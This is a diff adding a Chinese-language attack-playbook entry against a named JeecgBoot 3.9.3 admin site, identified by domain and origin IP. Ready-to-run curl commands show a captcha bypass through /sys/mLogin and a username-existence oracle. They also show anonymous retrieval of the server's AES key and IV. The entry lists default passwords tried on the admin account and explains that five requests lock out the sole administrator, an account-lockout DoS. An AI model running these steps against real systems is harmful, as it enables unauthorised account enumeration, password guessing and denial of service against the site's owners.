@@ -1,0 +1,63 @@
+## 资产与指纹
+- https://admin.dkfvtg.cn ，nginx/1.28.3 (Ubuntu)，源站 121.43.52.210
+- JeecgBoot 3.9.3（Shiro + JwtFilter；前端 SPA）
+- 真实 API 前缀：/jeecgboot （取自 /_app.config.js 的 VITE_GLOB_API_URL）
+  —— 注意 /jeecg-boot 会命中 SPA 兜底，是典型假阳性
+
+## 复现步骤（零凭据）
+```bash
+H='https://admin.dkfvtg.cn'; P='/jeecgboot'
+
+# ① 对照：Web 登录口要验证码
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"probe","password":"x","captcha":"0000","checkKey":"1"}' \
+  "$H$P/sys/login"
+#    → 200 {"success":false,"message":"验证码无效"}（证明站点确实装了验证码）
+
+# ② 主入口：mLogin 同 body 不带验证码
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"<AES密文>"}' "$H$P/sys/mLogin"
+#    → 进入口令校验分支，与 ① 的行为完全不同
+
+# ③ 用户名 oracle（关键两发）
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"admin","password":"<AES密文>"}' "$H$P/sys/mLogin"
+#    → "用户名或密码错误"          ⇒ 用户存在
+curl -sk --noproxy '*' -X POST -H 'Content-Type: application/json' \
+  -d '{"username":"qaRndsrczz9x","password":"<AES密文>"}' "$H$P/sys/mLogin"
+#    → "该用户不存在，请注册"      ⇒ 用户不存在
+```
+
+## 加密契约（匿名可取）
+```bash
+curl -sk --noproxy '*' "$H$P/sys/getEncryptedString"
+# → {"result":{"key":"1234567890adbcde","iv":"1234567890hjlkew"},"success":true}
+```
+- 算法：AES-128-CBC / PKCS7，password 字段传 base64 密文
+- key/iv 由服务端下发、单实例固定；换部署要重新取，不要抄死值
+
+## 判定标准
+1. /sys/login 报“验证码无效”，/sys/mLogin 不报；
+2. 存在用户返回“用户名或密码错误”（200/105B），不存在用户返回“该用户不存在，请注册”；
+3. ~~连续 N 发无 429、无账号锁定（本目标实测成立）~~ ← **已订正 2026-11-13**
+
+### ★ 失败计数判据订正（必读）
+原第 3 条只在「同一 username 失败 ≤5 次」区间成立，属观测窗口不足导致的**假阴性**：
+- 第 1–5 发：HTTP 200 / Content-Length 105 / `{"code":500,"message":"用户名或密码错误",...}`，归一化（timestamp 置 0）后 md5 逐字节同档 —— 此时**看起来完全没有防护**；
+- 第 6 发：HTTP 200 / Content-Length 149 / `{"code":500,"message":"该用户登录失败次数过多，请于10分钟后再次登录！","result":null,"success":false,"timestamp":...}`，响应头无 `Retry-After` / 无 `Set-Cookie` / 无 `x-access-token`；
+- ⇒ 失败计数**真实存在**，按 `username` 维度记，不校验验证码、不需要 token/Cookie、不按 IP 限速，阈值落在 6 发内，锁定时长服务端文案给出为 10 分钟；
+- ⇒ 任何匿名访客可用 5 个错误口令请求把唯一管理员账号锁出后台（账号锁定型 DoS），完整证据与影响边界见同族条目
+  `kb#29260 / jeecgboot-mlogin-account-lockout-dos`。
+
+**探测纪律**：判「有无锁定」时，必须对**同一 username 连续打满 ≥6 发**，且不得在不同叶/不同 body 形态/不同账号之间分散；命中锁定文案后立即停手，不做二次触发。
+
+## 已知结果边界
+- admin 确认存在，但默认口令 admin/123456、admin/admin、jeecg/123456 均失败；
+- 本条目沉淀的是“验证码缺失 + 存在性 oracle”两件套，不要夸大成一击接管；
+- “无锁定/无频控”**不是**本条的结论（见上订正），锁定向 DoS 单独沉淀在 kb#29260。
+
+## 常见坑
+- 打 /jeecg-boot 前缀常见 200 + HTML（SPA 兜底）→ 误判接口存在；
+- password 不加密会恒返“用户名或密码错误”，导致 oracle 失效（两态必须用同一加密方式）；
+- 部分实例网关层另加验证码/WAF，需先做 /sys/login 对照发；
+- 只发 5 发就断言“无锁定” → 假阴性（本条最贵的坑）。
